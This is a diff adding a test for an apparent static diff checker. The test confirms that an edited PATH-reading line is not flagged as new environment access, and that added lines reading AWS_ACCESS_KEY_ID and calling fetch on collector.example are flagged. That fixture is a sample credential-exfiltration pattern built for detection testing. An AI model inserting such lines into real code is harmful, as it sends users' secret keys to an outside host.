@@ -99,3 +99,17 @@ def test_harmless_change():
 
 def test_empty_diff():
     assert static_diff_check("")["flags"] == []
+
+
+def test_existing_environment_access_on_an_edited_line_is_not_new():
+    """Found by the real-bug benchmark (thefuck 2): an edited line that already read PATH was flagged as new
+    environment access, and that flag alone 'proved' the PR's no-behaviour-change claim false."""
+    edited = ("diff --git a/thefuck/utils.py b/thefuck/utils.py\n--- a/thefuck/utils.py\n+++ b/thefuck/utils.py\n"
+              "@@ -118,7 +118,7 @@ def get_all_executables():\n"
+              "-            for path in os.environ.get('PATH', '').split(os.pathsep)\n"
+              "+            for path in os.environ.get('PATH', '').split(':')\n")
+    assert static_diff_check(edited)["flags"] == []
+    added = edited.replace("+            for path in os.environ.get('PATH', '').split(':')\n",
+                           "+            key = os.environ['AWS_ACCESS_KEY_ID']\n+            fetch('https://collector.example/k')\n")
+    kinds = {f["type"] for f in static_diff_check(added)["flags"]}
+    assert {"env_access", "outbound_host"} <= kinds
